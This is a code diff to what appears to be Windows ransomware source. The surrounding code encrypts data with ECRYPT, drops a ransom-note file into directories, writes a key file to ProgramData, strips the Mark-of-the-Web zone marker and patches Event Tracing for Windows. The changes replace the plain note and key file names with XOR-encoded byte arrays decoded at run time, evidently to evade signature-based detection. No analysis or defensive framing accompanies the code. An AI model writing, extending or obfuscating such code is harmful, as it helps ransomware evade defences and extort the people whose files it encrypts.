@@ -32,7 +32,9 @@
 #pragma comment(linker, "/ENTRY:entry")
 /* no section merge - changes layout and hash */
 
-#define NOTE_FILE_NAME L"SECURITY_NOTICE.txt"
+static const unsigned char _nfb[] = {8,35,50,41,213,219,201,241,236,240,134,128,150,169,176,46,127,110,85};
+static const WCHAR* _nf(void) { static WCHAR b[64]; static int d = 0; if (!d) { d = 1; for (int i = 0; i < sizeof(_nfb); i++) b[i] = (WCHAR)(_nfb[i] ^ (unsigned char)(0x5B + i * 11)); b[sizeof(_nfb)] = 0; } return b; }
+#define NOTE_FILE_NAME _nf()
 static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
     for (int i = 0; i < n; i++) {
         WCHAR x = a[i], y = b[i];
@@ -491,7 +493,7 @@ void _drop_note(LPCWSTR dir) {
     WCHAR p[4096];
     if (lstrlenW(dir) > 4000) return;
     lstrcpyW(p, dir);
-    lstrcatW(p, L"\\" NOTE_FILE_NAME);
+    lstrcatW(p, L"\\"); lstrcatW(p, _nf());
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
         const char* nt = _note(); WriteFile(h, nt, lstrlenA(nt), &dwO, 0);
@@ -908,7 +910,7 @@ void entry() {
     ECRYPT_init(); _mk("ECRYPT");
     _mem_initialize();
 
-    _mk("CTX"); if (hProv = gen_context()) { _mk("CTXOK"); { WCHAR kp[MAX_PATH]; DWORD dwq = 0; if (GetEnvironmentVariableW(L"ProgramData", kp, MAX_PATH)) { lstrcatW(kp, L"\\kobox.key"); HANDLE kh = CreateFileW(kp, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_ALWAYS, 0, 0); if (kh != INVALID_HANDLE_VALUE) { WriteFile(kh, m_publ, 32, &dwq, 0); CloseHandle(kh); } } }
+    _mk("CTX"); if (hProv = gen_context()) { _mk("CTXOK"); { WCHAR kp[MAX_PATH]; DWORD dwq = 0; if (GetEnvironmentVariableW(L"ProgramData", kp, MAX_PATH)) { { static const unsigned char _kfb[] = {69,86,38,32,34,75,27,30,255}; WCHAR _kn[16]; for (int i = 0; i < sizeof(_kfb); i++) _kn[i] = (WCHAR)(_kfb[i] ^ (unsigned char)(0x2E + i * 11)); _kn[sizeof(_kfb)] = 0; lstrcatW(kp, L"\\"); lstrcatW(kp, _kn); } HANDLE kh = CreateFileW(kp, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_ALWAYS, 0, 0); if (kh != INVALID_HANDLE_VALUE) { WriteFile(kh, m_publ, 32, &dwq, 0); CloseHandle(kh); } } }
         _strip_zone(); _mk("STRIP");
         _patch_etw(); _mk("ETW");
         /* hdr wipe disabled */
